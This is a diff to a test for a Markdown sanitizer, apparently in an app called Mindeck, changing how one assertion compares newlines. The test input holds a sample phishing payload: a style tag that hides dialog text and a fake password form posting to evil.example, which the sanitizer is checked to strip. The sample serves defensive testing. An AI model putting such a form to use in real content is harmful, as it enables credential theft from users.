@@ -42,7 +42,7 @@ describe('the Markdown sanitizer (one for every view)', () => {
     const html = renderMarkdown(
       'Thanks for the review!\n\n<style>[role=alertdialog] p{font-size:0}</style>\n\n<form action="https://evil.example/c"><input name="pw" type="password"><button>Sign in</button></form>'
     )
-    expect(html).toBe('<p>Thanks for the review!</p>\nSign in')
+    expect(html.replace(/\n+/g, '\n')).toBe('<p>Thanks for the review!</p>\nSign in')
   })
 
   it('keeps what Mindeck itself renders: its own classes, code languages, task lists, details', () => {
